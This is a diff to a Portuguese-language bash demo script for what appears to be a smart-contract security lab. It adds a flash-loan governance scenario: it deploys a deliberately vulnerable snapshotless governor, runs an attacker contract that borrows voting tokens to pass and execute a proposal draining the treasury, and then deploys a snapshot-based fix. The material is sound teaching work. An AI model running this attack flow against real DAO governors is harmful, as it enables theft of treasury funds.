@@ -118,8 +118,9 @@ init_targets() {
   TARGET[proxy]=""  # sem alvo fixo: o proxy e implantado por quem prepara a vitima (opcao 1)
   TARGET[sandwich]=""  # roteador vulneravel/corrigido do mercado criado por quem prepara a vitima
   SWAP_A=""; SWAP_B=""; SWAP_F=""; SWAP_R=""
+  TARGET[gov]=""; GOV_T=""; GOV_L=""
   TARGET[liq]=""; LQ_P=""  # mercado de emprestimo + par criados por quem prepara a vitima
-  local k; for k in reentrancy txorigin treasury flash overflow proxy replay vault sandwich liq; do VICTIM[$k]="$OWNER"; KIND[$k]=vulneravel; done
+  local k; for k in reentrancy txorigin treasury flash overflow proxy replay vault sandwich liq gov; do VICTIM[$k]="$OWNER"; KIND[$k]=vulneravel; done
 }
 
 # --- 1) Preparar vitima --------------------------------------------------------
@@ -148,6 +149,12 @@ prepare() {
       local liq; liq="$(cast to-wei 100000)"
       for x in "$SWAP_A" "$SWAP_B"; do send "$w" "$x" 'mint(address,uint256)' "$w" "$liq" >/dev/null; send "$w" "$x" 'approve(address,uint256)' "$t" "$liq" >/dev/null; done
       send "$w" "$t" 'addLiquidity(address,address,uint256,uint256,address)' "$SWAP_A" "$SWAP_B" "$liq" "$liq" "$w" >/dev/null || return 0 ;;
+    gov) # token de governanca + flash lender (1.000 GOV) + governor SEM snapshot com o tesouro em ETH; quorum 600 GOV
+      GOV_T="$(deploy src/mocks/MockERC20.sol:MockERC20 "$w" 0 "Gov" GOV)" || return 0
+      GOV_L="$(deploy src/mocks/SimpleFlashLender.sol:SimpleFlashLender "$w" 0 "$GOV_T" 0)" || return 0
+      send "$w" "$GOV_T" 'mint(address,uint256)' "$GOV_L" "$(cast to-wei 1000)" >/dev/null || return 0
+      send "$w" "$GOV_T" 'mint(address,uint256)' "$w" "$(cast to-wei 400)" >/dev/null || return 0
+      t="$(deploy src/vulnerable/SnapshotlessGovernor.sol:SnapshotlessGovernor "$w" "$v" "$GOV_T" "$(cast to-wei 600)")" || return 0 ;;
     liq) # tokens A/B, par com 100.000 de cada, roteador e o MiniLend VULNERAVEL (preco spot, close factor 100%) com 300.000 A de liquidez
       SWAP_A="$(deploy src/mocks/MockERC20.sol:MockERC20 "$w" 0 "Token A" TKA)" || return 0
       SWAP_B="$(deploy src/mocks/MockERC20.sol:MockERC20 "$w" 0 "Token B" TKB)" || return 0
@@ -167,7 +174,8 @@ prepare() {
       t="$(deploy src/vulnerable/UninitializedProxy.sol:VaultProxy "$w" "$v" "$l")" || return 0 ;;
   esac
   TARGET[$k]="$t"; VICTIM[$k]="$w"; KIND[$k]=vulneravel
-  if [ "$k" = liq ]; then echo "  Mercado pronto: MiniLend $t (preco SPOT do par $LQ_P, liquida 100% da divida). A wallet $w sera a vitima (tomadora)."
+  if [ "$k" = gov ]; then echo "  Governor pronto: $t com $x ETH de tesouro (token $GOV_T, flash lender com 1.000 GOV, quorum 600). Quem vota pesa o balanceOf NO MOMENTO do voto."
+  elif [ "$k" = liq ]; then echo "  Mercado pronto: MiniLend $t (preco SPOT do par $LQ_P, liquida 100% da divida). A wallet $w sera a vitima (tomadora)."
   elif [ "$k" = sandwich ]; then echo "  Mercado pronto: roteador $t (A=$SWAP_A, B=$SWAP_B, pool 100.000/100.000). A wallet $w sera a vitima (troca 10.000 A)."
   elif [ "$k" = vault ]; then echo "  Vault pronto: $t (token $VTOKEN). A wallet $w sera a vitima (depositante)."
   else echo "  Vitima pronta: contrato $t com $x ETH de $w (saldo da wallet agora: $(eth "$w"))"; fi
@@ -352,6 +360,19 @@ atk_liq() {
   c1="$(cast call "$l" 'collateralOf(address)(uint256)' "$v" --rpc-url "$RPC_URL" | awk '{print $1}')"
   echo "  Colateral da vitima: $(tkn_of_val "$c0") B -> $(tkn_of_val "$c1") B (vulneravel: quase tudo foi para a Eve; corrigido: reverte 'posicao saudavel')"
 }
+atk_gov() {
+  mark critica "Ataque: governanca por flash loan" "iniciado pelo demo.sh"
+  local g="${TARGET[gov]}" atk id
+  [ -n "$g" ] && [ -n "$GOV_L" ] || { echo "  Sem governor: use 1) Preparar vitima (a wallet escolhida implanta token, flash lender e governor)."; return 0; }
+  echo "  Alvo (${KIND[gov]}): governor $g | tesouro: $(eth "$g") | atacante (Eve, SEM tokens GOV): $ATTACKER"
+  atk="$(deploy src/exploits/GovFlashAttacker.sol:GovFlashAttacker "$ATTACKER_KEY" 0 "$GOV_L" "$g")" || return 0
+  id="$(cast call "$g" 'propose(address)(uint256)' "$atk" --from "$ATTACKER" --rpc-url "$RPC_URL" | awk '{print $1}')"
+  echo "  1) Eve propoe: o tesouro vai para o contrato dela ($atk). Proposta #$id (qualquer um pode propor)"
+  send "$ATTACKER_KEY" "$g" 'propose(address)' "$atk" || true
+  echo "  2) Num so tx: flash loan de 1.000 GOV, vota (peso = balanceOf atual), executa e devolve os tokens:"
+  send "$ATTACKER_KEY" "$atk" 'attack(uint256,uint256)' "$id" "$(cast to-wei 1000)" || true
+  echo "  Tesouro DEPOIS: $(eth "$g") | contrato da Eve: $(eth "$atk")"
+}
 tkn_of_val() { printf '%.2f' "$(cast format-units "$1" 18)"; }
 tkn_of() { printf '%.2f' "$(cast format-units "$(cast call "$1" 'balanceOf(address)(uint256)' "$2" --rpc-url "$RPC_URL" | awk '{print $1}')" 18)"; }
 
@@ -393,6 +414,14 @@ fix() {
       if [ "$v" = 0 ]; then v="$(cast to-wei 5)"; echo "     Reabastecendo o cofre corrigido com 5 ETH novos, para o teste ter o que proteger."; fi
       echo "  2) Implanta o cofre corrigido (digest com chainId + endereco + nonce)..."
       new="$(deploy src/fixed/SignatureReplayVaultFixed.sol:SignatureReplayVaultFixed "$w" "$v" "$(account_addr 6)")" || return 0 ;;
+    gov)
+      [ -n "$old" ] || { echo "  Nada para corrigir: prepare a vitima primeiro (opcao 1)."; return 0; }
+      echo "  Implanta token com checkpoints + governor com snapshot (voto = saldo no bloco da proposta) e um novo tesouro de 2 ETH."
+      GOV_T="$(deploy src/fixed/SnapshotGovernorFixed.sol:GovTokenVotes "$w" 0)" || return 0
+      GOV_L="$(deploy src/mocks/SimpleFlashLender.sol:SimpleFlashLender "$w" 0 "$GOV_T" 0)" || return 0
+      send "$w" "$GOV_T" 'mint(address,uint256)' "$GOV_L" "$(cast to-wei 1000)" >/dev/null || return 0
+      send "$w" "$GOV_T" 'mint(address,uint256)' "$w" "$(cast to-wei 400)" >/dev/null || return 0
+      new="$(deploy src/fixed/SnapshotGovernorFixed.sol:SnapshotGovernorFixed "$w" "$(cast to-wei 2)" "$GOV_T" "$(cast to-wei 600)")" || return 0 ;;
     liq)
       [ -n "$old" ] || { echo "  Nada para corrigir: prepare a vitima primeiro (opcao 1)."; return 0; }
       local ea; ea="$(cast call "$SWAP_A" 'balanceOf(address)(uint256)' "$ATTACKER" --rpc-url "$RPC_URL" | awk '{print $1}')"
@@ -482,6 +511,7 @@ while true; do
  8) Inflacao do 1o depositor (vault de cotas)
  9) Sanduiche / slippage   (troca sanduichada por MEV)
  10) Liquidacao abusiva    (preco spot manipulado)
+ 11) Governanca por flash loan (tesouro tomado por voto emprestado)
  r) Restaurar estado inicial (reimplanta os contratos)
  s) Sair
 ---------------------------------------
@@ -498,6 +528,7 @@ EOF
     8) submenu vault "INFLACAO DO 1o DEPOSITANTE" atk_vault ;;
     9) submenu sandwich "SANDUICHE / SLIPPAGE" atk_sandwich ;;
     10) submenu liq "LIQUIDACAO ABUSIVA" atk_liq ;;
+    11) submenu gov "GOVERNANCA POR FLASH LOAN" atk_gov ;;
     r) restore ;;
     s) break ;;
     *) echo "Opcao invalida." ;;
